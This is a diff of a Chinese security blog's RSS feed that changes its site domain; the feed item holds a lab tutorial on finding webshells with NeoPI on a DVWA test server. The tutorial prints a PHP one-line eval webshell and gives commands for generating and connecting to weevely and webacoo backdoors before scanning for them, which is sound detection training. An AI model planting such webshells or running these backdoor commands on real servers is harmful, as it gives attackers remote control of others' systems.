@@ -2,23 +2,23 @@
 <rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>检测 on 知识带给我们自由</title>
-    <link>https://yuexuan521.github.io/zh/tags/%E6%A3%80%E6%B5%8B/</link>
+    <link>https://yuexuan.cv/zh/tags/%E6%A3%80%E6%B5%8B/</link>
     <description>检测 · 记录网络安全、CTF Writeup、渗透测试、网络攻防、应急响应、数字取证与入侵检测的技术笔记。</description>
     <image>
       <title>知识带给我们自由</title>
-      <url>https://yuexuan521.github.io/og-default.png</url>
-      <link>https://yuexuan521.github.io/og-default.png</link>
+      <url>https://yuexuan.cv/og-default.png</url>
+      <link>https://yuexuan.cv/og-default.png</link>
     </image>
     <generator>Hugo -- 0.160.1</generator>
     <language>zh-cn</language>
     <copyright>See this site&amp;rsquo;s source code here, licensed under GPLv3 ·</copyright>
     <lastBuildDate>Sun, 06 Sep 2026 09:00:00 +0800</lastBuildDate>
-    <atom:link href="https://yuexuan521.github.io/zh/tags/%E6%A3%80%E6%B5%8B/index.xml" rel="self" type="application/rss+xml" />
+    <atom:link href="https://yuexuan.cv/zh/tags/%E6%A3%80%E6%B5%8B/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>使用 NeoPI 检查 WebShell</title>
-      <link>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8neopi%E6%A3%80%E6%9F%A5webshell/</link>
+      <link>https://yuexuan.cv/zh/posts/%E4%BD%BF%E7%94%A8neopi%E6%A3%80%E6%9F%A5webshell/</link>
       <pubDate>Sun, 06 Sep 2026 09:00:00 +0800</pubDate>
-      <guid>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8neopi%E6%A3%80%E6%9F%A5webshell/</guid>
+      <guid>https://yuexuan.cv/zh/posts/%E4%BD%BF%E7%94%A8neopi%E6%A3%80%E6%9F%A5webshell/</guid>
       <description>使用 NeoPI 的统计检测方法识别经过混淆或加密的 WebShell 文件。</description>
       <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>使用NeoPI对黑客上传的webshell进行检测，查找webshell并进行清理。</p>
 <h2 id="知识点">【知识点】</h2><h3 id="1-neopi是什么">1. NeoPI是什么</h3><p>NeoPI是一个由Python所编写的脚本，它使用多种统计方法来检测存在于文本及脚本文件中的、经过伪装处理或加密过的内容。NeoPI的预期目的是帮助定位网页shell的隐藏代码标识。NeoPI在发展方面的重心在于创造一套可与其它现有检测方案（例如Linux恶意软件检测或传统的基于签名认证/密钥信息的检索手段）共同作用的强大工具。
@@ -39,8 +39,8 @@ NeoPI将对整个文件系统由基层目录开始进行循环扫描，并按照
 </ul>
 <h2 id="实验目标">【实验目标】</h2><p>掌握NeoPI对WebShell进行检测原理和工具基本使用。</p>
 <h2 id="实验步骤">【实验步骤】</h2><h3 id="1生成测试后门">1.生成测试后门</h3><p>（1）打开浏览器输入：http://10.0.0.50访问DVWA网站，该网站文件存储在/var/www/html/DVWA-master/目录下。</p>
-<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-9183e07684ee.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-9183e07684ee.webp"
+<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-9183e07684ee.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-9183e07684ee.webp"
          alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 1"
          
          loading="eager" decoding="async" fetchpriority="high" width="1363" height="613"/>
@@ -54,28 +54,28 @@ NeoPI将对整个文件系统由基层目录开始进行循环扫描，并按照
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">&lt;?php @eval($_POST[&#39;cmd&#39;]);?&gt;
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-a6da9a4a5766.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-a6da9a4a5766.webp"
+</div><p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-a6da9a4a5766.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-a6da9a4a5766.webp"
          alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 2"
          
          loading="lazy" decoding="async" width="669" height="117"/>
 </a></p>
 <p>（3）测试黑客留下的webshell后门是否可用，使用中国蚁剑进行测试。cd /root/Desktop/AntSword目录。执行./AntSword启动中国蚁剑。</p>
-<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-155ad2c4a5be.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-155ad2c4a5be.webp"
+<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-155ad2c4a5be.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-155ad2c4a5be.webp"
          alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 3"
          
          loading="lazy" decoding="async" width="1440" height="538"/>
 </a></p>
 <p>（4）添加shell 为http://10.0.0.50/shell/yjh.php 密码：cmd。保存并验证一句话木马可用。</p>
-<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-7b522ae13e64.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-7b522ae13e64.webp"
+<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-7b522ae13e64.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-7b522ae13e64.webp"
          alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 4"
          
          loading="lazy" decoding="async" width="943" height="772"/>
 </a>
-<a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-f04507273de9.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-f04507273de9.webp"
+<a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-f04507273de9.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-f04507273de9.webp"
          alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 5"
          
          loading="lazy" decoding="async" width="1440" height="410"/>
@@ -85,43 +85,43 @@ NeoPI将对整个文件系统由基层目录开始进行循环扫描，并按照
 <p>generate：创建后门文件
 cmd：连接后门文件使用的密码</p>
 </blockquote>
-<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-d114185b4c3a.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-d114185b4c3a.webp"
+<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-d114185b4c3a.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-d114185b4c3a.webp"
          alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 6"
          
          loading="lazy" decoding="async" width="1315" height="118"/>
 </a></p>
 <p>（6）测试weevely.php后门文件是否可用。执行命令：weevely http://10.0.0.50/shell/weevely.php cmd 连接后，执行ifconfig命令，如果显示网卡信息说明后门程序可用。</p>
-<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-3d58ec30a158.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-3d58ec30a158.webp"
+<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-3d58ec30a158.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-3d58ec30a158.webp"
          alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 7"
          
          loading="lazy" decoding="async" width="1018" height="879"/>
 </a></p>
 <p>（7）查看weevely.php文件，文件内容是经过代码混淆加密后的不可直接阅读文件。</p>
-<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-98fe6be34a7b.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-98fe6be34a7b.webp"
+<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-98fe6be34a7b.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-98fe6be34a7b.webp"
          alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 8"
          
          loading="lazy" decoding="async" width="1440" height="490"/>
 </a></p>
 <p>（8）使用webacoo生成一个后门文件为webacoo.php文件，并保存至/var/www/html/DVWA-master/shell目录下。执行命令：webacoo –g –o /var/www/html/DVWA-master/shell/webacoo.php 参数-g 创建后门文件，-o将文件输出到指定位置。</p>
-<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-ee7d05bd16a8.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-ee7d05bd16a8.webp"
+<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-ee7d05bd16a8.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-ee7d05bd16a8.webp"
          alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 9"
          
          loading="lazy" decoding="async" width="1060" height="256"/>
 </a></p>
 <p>（9）测试webacoo.php后门文件是否可用。执行命令：webacoo –t –u http://10.0.0.50/shell/webacoo.php 连接后，执行ifconfig命令，如果显示网卡信息说明后门程序可用。</p>
-<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-7edfed6f0845.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-7edfed6f0845.webp"
+<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-7edfed6f0845.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-7edfed6f0845.webp"
          alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 10"
          
          loading="lazy" decoding="async" width="1083" height="928"/>
 </a></p>
 <p>（10）查看webacoo.php文件，文件内容是经过代码混淆加密后的不可直接阅读文件。</p>
-<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-c892ec9bf11a.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-c892ec9bf11a.webp"
+<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-c892ec9bf11a.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-c892ec9bf11a.webp"
          alt="使用 NeoPI 检查 WebShell：1.生成测试后门 配图 11"
          
          loading="lazy" decoding="async" width="1440" height="234"/>
@@ -134,29 +134,29 @@ cmd：连接后门文件使用的密码</p>
 -l：设置为只运行最长的单词测试
 -i：设置此标志以仅运行重合索引测试。</p>
 </blockquote>
-<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-21815cf1215e.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-21815cf1215e.webp"
+<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-21815cf1215e.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-21815cf1215e.webp"
          alt="使用 NeoPI 检查 WebShell：2. 使用Neopi检测webshell 配图 12"
          
          loading="lazy" decoding="async" width="1128" height="859"/>
 </a></p>
 <p>（2）使用NeoPI工具对/var/www/html/DVWA-master/shell目录进行webshell后门文件扫描。执行命令：./neopi.py –c result.csv –a –A /var/www/html/DVWA-master/shell/</p>
-<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-b0aeb045a270.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-b0aeb045a270.webp"
+<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-b0aeb045a270.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-b0aeb045a270.webp"
          alt="使用 NeoPI 检查 WebShell：2. 使用Neopi检测webshell 配图 13"
          
          loading="lazy" decoding="async" width="1027" height="1080"/>
 </a></p>
 <p>（3）通过使用NeoPI工具对shell目录的扫描，发现了weevely.php和webacoo.php两个文件为可疑后门程序。但是通过前面3个测试，在shell目录下存在3个后门程序分别为：yjh.php、weevely.php和webacoo.php。那么最简单yjh.php文件在NeoPI工具扫描时却没有发现。
 （4）使用HM工具对shell目录进行扫描，结果发现yjh.php文件，其他的两个文件却没有发现。执行命令：./hm scan /var/www/html/DVWA-master/shell 。然后执行：cat result.csv文件。</p>
-<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-8ee51a8b5320.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-8ee51a8b5320.webp"
+<p><a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-8ee51a8b5320.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-8ee51a8b5320.webp"
          alt="使用 NeoPI 检查 WebShell：2. 使用Neopi检测webshell 配图 14"
          
          loading="lazy" decoding="async" width="1440" height="928"/>
 </a>
-<a class="post-img-view" data-fancybox="gallery" href="https://yuexuan521.github.io/images/emergency/em-877fbaf8fcd0.webp">
-    <img src="https://yuexuan521.github.io/images/emergency/em-877fbaf8fcd0.webp"
+<a class="post-img-view" data-fancybox="gallery" href="https://yuexuan.cv/images/emergency/em-877fbaf8fcd0.webp">
+    <img src="https://yuexuan.cv/images/emergency/em-877fbaf8fcd0.webp"
          alt="使用 NeoPI 检查 WebShell：2. 使用Neopi检测webshell 配图 15"
          
          loading="lazy" decoding="async" width="937" height="138"/>
